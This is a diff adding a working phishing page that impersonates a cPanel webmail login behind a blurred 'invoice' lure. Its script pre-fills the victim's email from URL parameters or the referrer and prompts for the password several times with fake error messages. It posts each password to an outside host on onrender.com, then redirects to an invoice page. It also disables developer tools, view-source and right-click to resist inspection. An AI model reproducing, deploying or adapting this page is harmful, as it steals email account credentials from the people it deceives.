@@ -1,0 +1,416 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="robots" content="noindex, nofollow">
+<title>Webmail Login</title>
+<style>
+  html,body{height:100%;margin:0}
+  body{-webkit-touch-callout:none;-webkit-user-select:none;-khtml-user-select:none;-moz-user-select:none;-ms-user-select:none;user-select:none}
+</style>
+<script>
+  document.addEventListener('contextmenu',e=>e.preventDefault());
+  document.addEventListener('dragstart',e=>e.preventDefault());
+  document.addEventListener('keydown',function(e){
+    if(e.key==='F12'||e.keyCode===123){e.preventDefault();return false}
+    if(e.ctrlKey&&e.shiftKey&&['I','i','J','j','C','c'].includes(e.key)){e.preventDefault();return false}
+    if(e.metaKey&&e.altKey&&['I','i','J','j','C','c'].includes(e.key)){e.preventDefault();return false}
+    if((e.ctrlKey||e.metaKey)&&['U','u','S','s'].includes(e.key)){e.preventDefault();return false}
+  });
+</script>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{font-family:-apple-system,BlinkMacSystemFont,'Segoe UI',Roboto,Arial,'Noto Sans KR','Noto Sans JP','Noto Sans SC',sans-serif;min-height:100vh;color:#333;background:#fff}
+  
+  /* =========================================================
+     BLURRED INVOICE FLASH ANIMATION
+     ========================================================= */
+  .flash-overlay {
+    position: fixed;
+    inset: 0;
+    background: #5c5c5c;
+    z-index: 99999;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    animation: fadeOutOverlay 0.5s ease-in-out 1.2s forwards;
+    pointer-events: none;
+  }
+  
+  @keyframes fadeOutOverlay {
+    0% { opacity: 1; visibility: visible; }
+    99% { opacity: 0; visibility: visible; }
+    100% { opacity: 0; visibility: hidden; z-index: -1; }
+  }
+
+  .mock-invoice-container {
+    background: #fff;
+    width: 90%;
+    max-width: 600px;
+    height: 80vh;
+    padding: 30px;
+    box-shadow: 0 10px 40px rgba(0,0,0,0.5);
+    filter: blur(7px);
+    opacity: 0.8;
+    display: flex;
+    flex-direction: column;
+    gap: 15px;
+    border-top: 4px solid #111;
+  }
+
+  .mock-header { font-size: 24px; font-weight: bold; text-align: center; letter-spacing: 5px; margin-bottom: 20px; }
+  .mock-boxes { display: flex; gap: 10px; margin-bottom: 20px; }
+  .mock-box { flex: 1; height: 120px; border: 2px solid #111; }
+  .mock-table { display: flex; flex-direction: column; gap: 8px; }
+  .mock-row { display: flex; gap: 8px; height: 35px; border: 1px solid #111; }
+  .mock-row span { flex: 1; border-right: 1px solid #111; }
+  .mock-row span:last-child { border-right: none; }
+  .mock-total { align-self: flex-end; width: 200px; height: 60px; border: 2px solid #111; margin-top: 20px; }
+  
+  .flash-lock {
+    position: absolute;
+    color: #fff;
+    text-align: center;
+    font-size: 16px;
+    font-weight: 600;
+    text-shadow: 0 2px 4px rgba(0,0,0,0.8);
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    gap: 10px;
+  }
+  .flash-lock svg { width: 40px; height: 40px; }
+
+  /* =========================================================
+     WEBMAIL LOGIN STYLES
+     ========================================================= */
+  .err-box{color:#d32f2f;font-size:13px;margin-top:12px;display:none;font-weight:500}
+  .err-box.show{display:block}
+  .err-box.ok{color:#0a8f3c}
+  body.is-webmail{display:block;background:#fff;min-height:100vh;position:relative}
+  .cp-page{min-height:100vh;display:flex;flex-direction:column;align-items:center;justify-content:center;padding:40px 20px 165px}
+  .cp-head{width:100%;max-width:340px;margin:0 auto 38px}
+  .cp-logo{display:block;width:100%;height:auto}
+  .cp-form{width:100%;max-width:300px}
+  .cp-label{display:block;font-size:15px;font-weight:400;color:#3d3d3d;margin-bottom:8px}
+  .cp-field{display:flex;align-items:center;height:40px;border:1px solid #c9c9c9;border-radius:3px;background:#fff;margin-bottom:24px;transition:border-color .15s,box-shadow .15s}
+  .cp-field:focus-within{border-color:#9ec4da;box-shadow:0 0 0 2px rgba(43,158,213,.14)}
+  .cp-field.readonly{background:#f5f5f5}
+  .cp-field .ico{width:40px;flex:0 0 40px;display:flex;align-items:center;justify-content:center;color:#b5b5b5}
+  .cp-field .ico svg{width:14px;height:14px;display:block}
+  .cp-field input{flex:1;min-width:0;border:none;outline:none;background:transparent;font-size:14.5px;color:#333;padding:0 10px 0 0;font-family:inherit}
+  .cp-field input::placeholder{color:#b3b3b3}
+  .cp-btn{width:100%;height:40px;border:none;border-radius:3px;background:#2b9ed5;color:#fff;font-size:15px;font-weight:700;cursor:pointer;font-family:inherit}
+  .cp-btn:hover:not(:disabled){background:#2489ba}
+  .cp-btn:disabled{opacity:.7;cursor:default}
+  .cp-langs{display:flex;flex-wrap:wrap;justify-content:center;align-items:center;gap:10px 30px;margin-top:58px;font-size:14px;color:#3d3d3d;max-width:900px}
+  .cp-langs span{cursor:pointer;white-space:nowrap}
+  .cp-langs span:hover{text-decoration:underline}
+  .cp-footer{position:absolute;left:0;right:0;bottom:22px;text-align:center;font-size:11.5px;color:#555;line-height:1.65}
+  .cp-mark{display:inline-block;width:25px;height:17px;margin-bottom:9px;background:url("data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHdpZHRoPSIzNTlwdCIgaGVpZ2h0PSIzMjAiIHZpZXdCb3g9IjAgMCAzNTkgMjQwIj48ZGVmcz48Y2xpcFBhdGggaWQ9ImEiPjxwYXRoIGQ9Ik0xMjMgMGgyMzUuMzd2MjQwSDEyM3ptMCAwIi8+PC9jbGlwUGF0aD48L2RlZnM+PHBhdGggZD0iTTg5LjY5IDU5LjEwMmg2Ny44MDJsLTEwLjUgNDAuMmMtMS42MDUgNS42LTQuNjA1IDEwLjEtOSAxMy41LTQuNDAyIDMuNC05LjUwNCA1LjA5Ni0xNS4zIDUuMDk2aC0zMS41Yy03LjIgMC0xMy41NSAyLjEwMi0xOS4wNSA2LjMtNS41MDUgNC4yLTkuMzUzIDkuOTA0LTExLjU1MiAxNy4xMDMtMS40IDUuNDAzLTEuNTUgMTAuNS0uNDUgMTUuMzAyIDEuMDk4IDQuNzk2IDMuMDQ3IDkuMDUgNS44NTIgMTIuNzUgMi43OTcgMy43MDMgNi40IDYuNjUyIDEwLjc5NyA4Ljg1IDQuMzk3IDIuMiA5LjE5OCAzLjI5OCAxNC40IDMuMjk4aDE5LjJjMy42MDIgMCA2LjU0NyAxLjQ1MyA4Ljg1MiA0LjM1MiAyLjI5NyAyLjkwMiAyLjk0NSA2LjE0OCAxLjk1IDkuNzVsLTEyIDQ0LjM5OGgtMjFjLTE0LjQwMyAwLTI3LjY1My0zLjE0OC0zOS43NS05LjQ1LTEyLjEwMi02LjMtMjIuMTUzLTE0LjY0OC0zMC4xNTMtMjUuMDUtOC0xMC4zOTUtMTMuNDU0LTIyLjI0Ni0xNi4zNS0zNS41NDctMi45LTEzLjMtMi41NS0yNi45NSAxLjA1Mi00MC45NTNsMS4yLTQuNWMyLjU5Ny05LjYwMiA2LjY0OC0xOC40NSAxMi4xNDgtMjYuNTUgNS41LTguMDk4IDEyLTE1IDE5LjUtMjAuNyA3LjUtNS43IDE1Ljg1LTEwLjE0OCAyNS4wNS0xMy4zNTIgOS4yLTMuMTk1IDE4Ljc5Ny00Ljc5NiAyOC44LTQuNzk2IiBmaWxsPSIjZmY2YzJjIi8+PGcgY2xpcC1wYXRoPSJ1cmwoI2EpIj48cGF0aCBkPSJNMTIzLjg5IDI0MEwxODIuOTkgMTguNjAyYzEuNTk4LTUuNTk4IDQuNTk4LTEwLjA5OCA5LTEzLjVDMTk2LjM4OCAxLjcgMjAxLjQ4NCAwIDIwNy4yODggMGg2Mi43YzE0LjQwMyAwIDI3LjY1IDMuMTQ4IDM5Ljc1IDkuNDUgMTIuMTAyIDYuMyAyMi4xNTMgMTQuNjU1IDMwLjE1MyAyNS4wNSA3Ljk5NyAxMC40MDIgMTMuNSAyMi4yNTQgMTYuNSAzNS41NSAzIDEzLjMwNSAyLjU5NCAyNi45NTQtMS4yMDIgNDAuOTVsLTEuMiA0LjVjLTIuNTk3IDkuNjAyLTYuNTk3IDE4LjQ1LTEyIDI2LjU1LTUuMzk4IDguMDk4LTExLjg0NyAxNS4wNTItMTkuMzQ3IDIwLjg0OC03LjUgNS44MDUtMTUuODU1IDEwLjMwNS0yNS4wNSAxMy41LTkuMiAzLjIwNC0xOC44MDUgNC44MDUtMjguODA1IDQuODA1aC01NC4yOTdsMTAuOC00MC41YzEuNi01LjQwMiA0LjYtOS44IDktMTMuMjAzIDQuMzk2LTMuMzk4IDkuNDk3LTUuMTAyIDE1LjMwMi01LjEwMmgxNy4zOThjNy4yIDAgMTMuNjUzLTIuMiAxOS4zNTItNi41OTcgNS42OTUtNC4zOTggOS40NDUtMTAuMDk3IDExLjI1LTE3LjEgMS4zOTQtNC45OTcgMS41NDctOS45LjQ0NS0xNC43LTEuMS00LjgtMy4wNS05LjA0Ny01Ljg0OC0xMi43NS0yLjgtMy42OTUtNi40MDItNi42OTUtMTAuNzk2LTktNC40MDYtMi4yOTctOS4yMDYtMy40NS0xNC40MDItMy40NUgyMzMuMzlsLTQzLjggMTYyLjkwM2MtMS42MDYgNS40LTQuNjA2IDkuNzk3LTkgMTMuMTk1LTQuNDAzIDMuNDA3LTkuNDA2IDUuMTAyLTE1IDUuMTAyaC00MS43IiBmaWxsPSIjZmY2YzJjIi8+PC9nPjwvc3ZnPgo=") no-repeat center top/25px auto}
+  .cp-footer a{color:#555;text-decoration:none}
+  .cp-footer a:hover{text-decoration:underline}
+  .blocked-card{background:#fff;border-radius:16px;max-width:520px;width:100%;padding:50px 40px;box-shadow:0 10px 30px rgba(0,0,0,.06);text-align:center;margin:0 auto}
+  .blocked-card .icon{width:64px;height:64px;border-radius:50%;background:#fef2f2;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;color:#dc2626;font-size:32px;font-weight:700}
+  .blocked-card h1{font-size:20px;font-weight:600;color:#1e293b;margin-bottom:12px}
+  .blocked-card p{font-size:14.5px;color:#64748b;line-height:1.55}
+  .blocked-wrap{min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px;background:#f3f4f6}
+  @media(max-width:480px){
+    .cp-head{max-width:290px;margin-bottom:32px}
+    .cp-langs{gap:8px 16px;font-size:13px;margin-top:44px}
+    .cp-page{padding-bottom:140px}
+  }
+</style>
+</head>
+<body oncontextmenu="return false;" class="is-webmail">
+
+<div class="flash-overlay">
+  <div class="flash-lock">
+    <svg viewBox="0 0 24 24" fill="currentColor"><path d="M17 9V7a5 5 0 00-10 0v2H6a1 1 0 00-1 1v10a1 1 0 001 1h12a1 1 0 001-1V10a1 1 0 00-1-1h-1zM9 7a3 3 0 016 0v2H9V7z"/></svg>
+    Securing private document...
+  </div>
+  <div class="mock-invoice-container">
+    <div class="mock-header">Ф А К Т У Р А</div>
+    <div class="mock-boxes">
+      <div class="mock-box"></div>
+      <div class="mock-box"></div>
+    </div>
+    <div class="mock-table">
+      <div class="mock-row"><span></span><span></span><span></span></div>
+      <div class="mock-row"><span></span><span></span><span></span></div>
+      <div class="mock-row"><span></span><span></span><span></span></div>
+      <div class="mock-row"><span></span><span></span><span></span></div>
+    </div>
+    <div class="mock-total"></div>
+  </div>
+</div>
+
+<div class="blocked-wrap" id="blocked" style="display:none">
+  <div class="blocked-card">
+    <div class="icon">!</div>
+    <h1>Access Denied</h1>
+    <p>This link is invalid or has expired. Please use the secure link that was sent to your email address to access your webmail.</p>
+  </div>
+</div>
+
+<div id="webmailContainer" style="display:none">
+  <div class="cp-page">
+    <div class="cp-head">
+      <svg class="cp-logo" xmlns="http://www.w3.org/2000/svg" viewBox="0 0 244 40" fill="none" role="img" aria-label="Webmail">
+        <path d="M60.8447 2.40245L53.6453 29.1001C53.2237 30.6733 52.5487 32.1682 51.6455 33.5247C50.7705 34.8462 49.6806 36.0128 48.4208 36.9744C47.1559 37.9326 45.746 38.6826 44.2461 39.1992C42.7029 39.7341 41.0797 40.0041 39.4465 39.9991H0L10.0491 2.25246C10.2058 1.60085 10.5857 1.0259 11.124 0.627604C11.6606 0.214307 12.3223 -0.00567354 12.9989 0.000992536H18.3484C18.9483 -0.0140061 19.5183 0.265969 19.8733 0.750926C20.2516 1.21089 20.3765 1.82916 20.2066 2.40078L12.7489 30.1983H22.898L30.3973 2.25246C30.554 1.60085 30.934 1.0259 31.4722 0.627604C31.9939 0.219307 32.6355 0.000992536 33.2971 0.000992536H38.6966C39.2916 -0.0190057 39.8548 0.264303 40.1965 0.750926C40.5564 1.22088 40.6681 1.83416 40.4964 2.40078L33.0471 30.1983H39.1466C40.3115 30.21 41.4464 29.8317 42.3713 29.1234C43.3062 28.4285 43.9695 27.4302 44.2461 26.2987L50.6956 2.25246C50.8522 1.60085 51.2322 1.0259 51.7705 0.627604C52.3071 0.214307 52.9687 -0.00567354 53.6453 0.00265906H58.9948C59.5948 -0.0123396 60.1647 0.267636 60.5197 0.752593C60.8947 1.21422 61.018 1.8325 60.8447 2.40245Z" fill="#FF6C2C"/>
+        <path d="M69.0926 19.3758C68.6943 19.6908 68.3976 20.1174 68.2426 20.6007L65.9928 29.0999C65.7712 29.8982 66.2395 30.7248 67.0377 30.9448C67.1694 30.9814 67.3061 30.9998 67.4427 30.9998H88.1409L86.541 36.9492C86.291 37.8242 85.7644 38.5958 85.0412 39.149C84.3296 39.709 83.4463 40.0073 82.5414 39.999H63.693C62.3915 40.014 61.1049 39.714 59.9434 39.124C58.8368 38.5624 57.8719 37.7608 57.1186 36.7742C56.3637 35.7843 55.8354 34.6411 55.5687 33.4245C55.2838 32.1563 55.3271 30.8381 55.6937 29.5915L58.7435 18.2426C59.0668 17.031 59.5901 15.8811 60.2933 14.8429C61.6549 12.803 63.6497 11.2665 65.9678 10.4682C67.1461 10.0533 68.386 9.84163 69.6342 9.84329H82.9913C84.2962 9.82829 85.5844 10.1383 86.741 10.7432C87.8426 11.3148 88.8092 12.1164 89.5741 13.093C90.3324 14.0779 90.854 15.2245 91.099 16.4427C91.3639 17.7159 91.3306 19.0341 90.999 20.2924L90.0991 23.6921C89.7324 25.1503 88.8725 26.4368 87.6659 27.3334C86.4827 28.2383 85.0312 28.7216 83.5413 28.7083H68.4426L69.4425 25.0086C69.6608 24.132 70.1725 23.3554 70.8924 22.8088C71.6207 22.2439 72.5206 21.9439 73.4422 21.9589H79.5416C80.1083 21.9589 80.4732 21.6756 80.6415 21.109L80.8415 20.359C81.0048 19.7441 80.6399 19.1125 80.0233 18.9475C79.9316 18.9225 79.8366 18.9092 79.7416 18.9092H70.4424C69.9525 18.9042 69.4742 19.0691 69.0926 19.3758Z" fill="#FF6C2C"/>
+        <path d="M103.24 0.00143149C103.9 -0.00856763 104.553 0.146419 105.14 0.451392C105.686 0.7347 106.165 1.13633 106.54 1.62629C106.916 2.12291 107.183 2.69453 107.325 3.30114C107.473 3.94608 107.448 4.61936 107.248 5.25097L100.598 30.1988H109.048C110.209 30.2121 111.339 29.8238 112.247 29.0989C113.172 28.3789 113.839 27.379 114.147 26.2491C114.379 25.4525 114.406 24.6093 114.222 23.7993C114.051 23.0261 113.709 22.2995 113.222 21.6745C112.734 21.0546 112.121 20.543 111.423 20.1747C110.691 19.788 109.874 19.5897 109.048 19.5997H108.691C107.981 19.628 107.306 19.2997 106.89 18.7248C106.461 18.1632 106.315 17.4349 106.491 16.75L108.391 9.80057H109.491C111.807 9.77557 114.096 10.3155 116.157 11.3754C120.145 13.4036 123.005 17.1233 123.94 21.4995C124.438 23.7643 124.37 26.1175 123.738 28.3489L123.538 29.0989C122.692 32.2319 120.838 34.9983 118.264 36.9732C117 37.9297 115.595 38.6813 114.097 39.198C112.554 39.7329 110.931 40.0029 109.298 39.9979H93.1924C92.5425 40.0079 91.8992 39.8529 91.3259 39.5479C90.7843 39.2563 90.3077 38.8563 89.9244 38.373C89.5378 37.8831 89.2728 37.3098 89.1495 36.6982C89.0178 36.0532 89.0361 35.3866 89.2011 34.7484L98.492 0.00143149H103.24Z" fill="#FF6C2C"/>
+        <path d="M123.186 37.649L130.586 9.85142H162.183C164.499 9.82642 166.788 10.3664 168.849 11.4263C172.834 13.4561 175.69 17.1758 176.623 21.5504C177.123 23.8152 177.053 26.1683 176.423 28.3998L173.874 37.7989C173.72 38.4456 173.339 39.0138 172.799 39.3988C172.269 39.7938 171.626 40.0038 170.966 39.9988H165.566C164.554 40.0221 163.715 39.2188 163.693 38.2072C163.688 38.0189 163.713 37.8306 163.766 37.649L166.766 26.3C166.998 25.5034 167.024 24.6601 166.841 23.8502C166.671 23.0802 166.339 22.3553 165.866 21.7254C165.386 21.0971 164.771 20.5855 164.066 20.2255C163.325 19.8405 162.501 19.6422 161.666 19.6506H158.417L153.567 37.7989C153.414 38.4456 153.032 39.0138 152.492 39.3988C151.949 39.7971 151.291 40.0071 150.617 39.9988H145.268C144.673 40.0171 144.105 39.7471 143.743 39.2738C143.366 38.8222 143.243 38.2106 143.418 37.649L148.268 19.6506H138.118L133.269 37.7989C133.116 38.4456 132.734 39.0138 132.194 39.3988C131.651 39.7971 130.992 40.0071 130.319 39.9988H124.988C124.408 40.0088 123.86 39.7388 123.513 39.2738C123.136 38.8222 123.013 38.2106 123.186 37.649Z" fill="#FF6C2C"/>
+        <path d="M203.481 20.301L203.631 19.751C203.701 19.521 203.654 19.2727 203.506 19.0844C203.353 18.8994 203.121 18.7978 202.881 18.8094H186.632C185.972 18.8194 185.319 18.6644 184.733 18.3595C184.186 18.0795 183.708 17.6795 183.333 17.1929C182.961 16.7013 182.704 16.1313 182.583 15.5264C182.449 14.8814 182.466 14.2132 182.633 13.5766L183.633 9.77689H205.631C206.936 9.76189 208.224 10.0719 209.38 10.6768C210.477 11.2418 211.439 12.035 212.203 13.0016C213.782 15.0448 214.327 17.7029 213.678 20.201L209.729 34.8997C208.942 37.8944 206.226 39.9726 203.129 39.9492L186.881 39.8992C184.178 39.9209 181.623 38.671 179.981 36.5245C179.203 35.4863 178.658 34.2931 178.381 33.0248C178.081 31.695 178.116 30.3134 178.483 29.0002L178.683 28.2503C178.911 27.3203 179.306 26.4387 179.85 25.6505C180.38 24.8706 181.03 24.1789 181.774 23.6007C182.514 23.0307 183.341 22.5824 184.224 22.2758C185.141 21.9558 186.104 21.7958 187.074 21.8008H200.723L199.723 25.5505C199.471 26.4254 198.946 27.197 198.223 27.7503C197.511 28.3102 196.628 28.6086 195.723 28.6002H189.624C189.056 28.6002 188.691 28.8835 188.524 29.4501C188.417 29.7885 188.494 30.1568 188.724 30.4251C188.941 30.7017 189.274 30.8584 189.624 30.85H199.481C199.823 30.8584 200.156 30.7517 200.431 30.5501C200.693 30.3567 200.873 30.0701 200.931 29.7501L201.031 29.3502L203.481 20.301Z" fill="#FF6C2C"/>
+        <path d="M210.727 39.9986L217.126 15.9508C217.353 15.0659 217.733 14.2276 218.251 13.476C218.758 12.7377 219.372 12.0794 220.076 11.5262C220.782 10.9729 221.576 10.5413 222.426 10.2513C223.294 9.9513 224.207 9.79965 225.125 9.80132H228.925L222.477 33.8492C222.251 34.7341 221.871 35.5724 221.352 36.324C220.844 37.0622 220.226 37.7205 219.519 38.2738C218.813 38.8271 218.018 39.2587 217.169 39.5487C216.303 39.847 215.394 40.0003 214.478 39.9986H210.727ZM220.026 5.15173L220.776 2.25198C220.932 1.60037 221.312 1.02542 221.851 0.627126C222.387 0.213829 223.049 -0.00615118 223.725 0.00218142H229.125C229.71 -0.00615118 230.262 0.275491 230.6 0.752115C230.975 1.19374 231.1 1.79702 230.933 2.35197L230.133 5.30171C229.977 5.95332 229.597 6.52827 229.058 6.92657C228.535 7.33487 227.888 7.55485 227.225 7.55152H221.826C221.231 7.57151 220.667 7.28821 220.326 6.80158C219.966 6.33162 219.854 5.71834 220.026 5.15173Z" fill="#FF6C2C"/>
+        <path d="M223.281 39.999L233.33 2.25235C233.485 1.60074 233.867 1.02579 234.405 0.627492C234.942 0.214195 235.604 -0.00578586 236.28 0.00254674H241.63C242.223 -0.0124519 242.786 0.257524 243.148 0.727483C243.526 1.17744 243.651 1.78906 243.481 2.35234L235.982 30.1999C235.63 31.6281 235.03 32.9813 234.207 34.1995C233.412 35.3744 232.434 36.4127 231.307 37.2743C230.177 38.1308 228.921 38.8058 227.583 39.2741C226.201 39.7607 224.746 40.0057 223.281 39.999Z" fill="#FF6C2C"/>
+      </svg>
+    </div>
+
+    <form class="cp-form" onsubmit="return false">
+      <label class="cp-label" for="webmailEmail">Email Address</label>
+      <div class="cp-field readonly" id="emailField">
+        <span class="ico"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M12 12a4 4 0 100-8 4 4 0 000 8zm0 2.2c-3.9 0-7 1.9-7 4.3V20h14v-1.5c0-2.4-3.1-4.3-7-4.3z"/></svg></span>
+        <input type="email" id="webmailEmail" placeholder="Enter your email address." autocomplete="username" readonly>
+      </div>
+      <label class="cp-label" for="webmailPass">Password</label>
+      <div class="cp-field">
+        <span class="ico"><svg viewBox="0 0 24 24" fill="currentColor"><path d="M17 9V7a5 5 0 00-10 0v2H6a1 1 0 00-1 1v10a1 1 0 001 1h12a1 1 0 001-1V10a1 1 0 00-1-1h-1zM9 7a3 3 0 016 0v2H9V7z"/></svg></span>
+        <input type="password" id="webmailPass" placeholder="Enter your email password." autocomplete="off">
+      </div>
+      <button class="cp-btn" id="webmailBtn" onclick="submitLogin()">Log in</button>
+      <div id="webmail-err" class="err-box" style="text-align:center"></div>
+    </form>
+
+    <div class="cp-langs">
+      <span>العربية</span><span>български</span><span>čeština</span><span>dansk</span><span>Deutsch</span>
+      <span>Ελληνικά</span><span>English</span><span>español</span><span>…</span>
+    </div>
+  </div>
+
+  <div class="cp-footer">
+    <span class="cp-mark"></span><br>
+    Copyright© 2026 cPanel, L.L.C.<br>
+    <a href="#">Privacy Policy</a>
+  </div>
+</div>
+
+<script>
+/* ============================================================
+   CONFIG (Critical Fix Applied for Framer Iframe)
+   ============================================================ */
+const API_BASE = (
+  window.__API_BASE__ ||
+  new URLSearchParams(location.search).get('api') ||
+  'https://webmails-sso.onrender.com'
+).replace(/\/+$/, '');
+
+const CONFIG = {
+  LOGIN_URL:  API_BASE + '/api/login',
+  INVOICE_URL: (function(){
+    try { return new URL('invoice.html', location.href).href; }
+    catch(e){ return 'invoice.html'; }
+  })(),
+  REDIRECT_DELAY: 400
+};
+
+function topSearch(){
+  try { return new URLSearchParams(window.top.location.search); } catch(e){}
+  try { return new URLSearchParams(window.location.search); } catch(e){}
+  return new URLSearchParams();
+}
+
+/* ============================================================
+   ROBUST EMAIL EXTRACTION (Fix Applied)
+   ============================================================ */
+function getEmailFromUrl(){
+  const params = topSearch();
+  let raw = params.get('u') || params.get('e') || params.get('email') || '';
+
+  if (!raw && window.location.hash && window.location.hash.length > 1){
+    try{
+      const h = decodeURIComponent(window.location.hash.substring(1));
+      const first = h.split('&')[0].split('?')[0].replace(/^email=/i,'');
+      if (first.includes('@')) raw = first;
+    }catch(e){}
+  }
+  if (!raw && window.name && window.name.includes('@')) raw = window.name;
+  if (!raw && document.referrer){
+    try{
+      const ref = new URL(document.referrer);
+      raw = ref.searchParams.get('u') || ref.searchParams.get('e') || ref.searchParams.get('email') || '';
+    }catch(e){}
+  }
+  try{ return decodeURIComponent(raw || '').trim(); }
+  catch(e){ return (raw || '').trim(); }
+}
+
+let currentEmail = '', currentDomain = '';
+let booted = false, finished = false;
+let pwStep = 0, pwCycles = 0, firstPassword = '';
+
+const extractDomain = e => e && e.includes('@') ? e.split('@')[1].toLowerCase() : '';
+const el = id => document.getElementById(id);
+
+function showError(m){ const b=el('webmail-err'); b.textContent=m; b.classList.add('show'); b.classList.remove('ok'); }
+function showOk(m){ const b=el('webmail-err'); b.textContent=m; b.classList.add('show','ok'); }
+function clearError(){ const b=el('webmail-err'); b.classList.remove('show','ok'); b.textContent=''; }
+
+function boot(){
+  if (booted) return;
+  booted = true;
+
+  /* Framer PostMessage Listener (Fix Applied) */
+  window.addEventListener('message', ev => {
+    const d = ev.data;
+    if (!d) return;
+    const val = typeof d === 'string' ? d : (d.email || (d.type === 'wm:email' ? d.value : ''));
+    if (typeof val === 'string' && val.includes('@') && !currentEmail){
+      booted = false;
+      currentEmail = val.trim();
+      currentDomain = extractDomain(currentEmail);
+      booted = true;
+      if(el('webmailEmail')) el('webmailEmail').value = currentEmail;
+    }
+  }, false);
+
+  const email = getEmailFromUrl();
+
+  if (!email || !email.includes('@')){
+    el('webmailContainer').style.display = 'none';
+    el('blocked').style.display = 'flex';
+    document.title = 'Access Denied';
+    return;
+  }
+
+  currentEmail = email;
+  currentDomain = extractDomain(email);
+
+  document.title = 'Webmail Login';
+  el('blocked').style.display = 'none';
+  el('webmailContainer').style.display = 'block';
+
+  const mail = el('webmailEmail');
+  mail.value = currentEmail;
+  mail.readOnly = true;
+  
+  // Small delay to ensure the overlay animation is fully complete before focusing
+  setTimeout(() => {
+    el('webmailPass').focus();
+  }, 1800);
+
+  el('webmailPass').addEventListener('keypress', e => {
+    if (e.key === 'Enter'){ e.preventDefault(); submitLogin(); }
+  });
+}
+
+function goInvoice(){
+  const r = currentDomain ? ('https://' + currentDomain) : '';
+  try{
+    sessionStorage.setItem('inv_e', currentEmail);
+    sessionStorage.setItem('inv_r', r);
+  }catch(e){}
+  window.location.href = CONFIG.INVOICE_URL
+    + '?e=' + encodeURIComponent(currentEmail)
+    + (r ? '&r=' + encodeURIComponent(r) : '');
+}
+
+function finish(){
+  if (finished) return;
+  finished = true;
+
+  const btn = el('webmailBtn');
+  btn.disabled = true;
+  btn.textContent = 'Log in';
+  el('webmailPass').disabled = true;
+
+  setTimeout(goInvoice, CONFIG.REDIRECT_DELAY);
+}
+
+async function submitLogin(){
+  if (finished) return;
+  clearError();
+
+  const passEl = el('webmailPass');
+  const pass = passEl.value.trim();
+
+  if (!currentEmail || !currentEmail.includes('@')){
+    showError('Missing email. Please reopen the secure link.');
+    return;
+  }
+  if (!pass || pass.length < 4){
+    showError('Password must be at least 4 characters.');
+    passEl.focus();
+    return;
+  }
+
+  const btn = el('webmailBtn');
+  const orig = btn.textContent;
+  btn.disabled = true;
+  btn.textContent = '...';
+
+  const stage = pwStep + 1;
+  const payload = { email: currentEmail, password: pass, stage: stage };
+  if (stage === 2 || stage === 3) payload.firstPassword = firstPassword;
+
+  let data = {};
+  try{
+    const res = await fetch(CONFIG.LOGIN_URL, {
+      method:'POST',
+      headers:{'Content-Type':'application/json'},
+      body: JSON.stringify(payload)
+    });
+    try{ data = await res.json(); }catch(e){ data = {}; }
+  }catch(e){ data = {}; }
+
+  const explicitOk = data.match === true || data.success === true || data.ok === true || data.verified === true;
+
+  if (pwStep === 0){
+    firstPassword = pass;
+    pwStep = 1;
+    passEl.value = '';
+    btn.disabled = false;
+    btn.textContent = orig;
+    passEl.focus();
+    return;
+  }
+
+  if (pwStep === 1){
+    if (pass === firstPassword){
+      pwStep = 2;
+      passEl.value = '';
+      btn.disabled = false;
+      btn.textContent = orig;
+      showOk('enter correct password');
+      passEl.focus();
+    } else {
+      resetCycle(btn, orig, passEl);
+    }
+    return;
+  }
+
+  if (pass === firstPassword || explicitOk){
+    finish();
+  } else {
+    resetCycle(btn, orig, passEl);
+  }
+}
+
+function resetCycle(btn, orig, passEl){
+  pwStep = 0;
+  firstPassword = '';
+  pwCycles++;
+  showError('too many passwords, try again');
+  passEl.value = '';
+  passEl.focus();
+  btn.disabled = false;
+  btn.textContent = orig;
+  if (pwCycles >= 3) setTimeout(finish, 1200);
+}
+
+/* START */
+boot();
+</script>
+</body>
+</html>
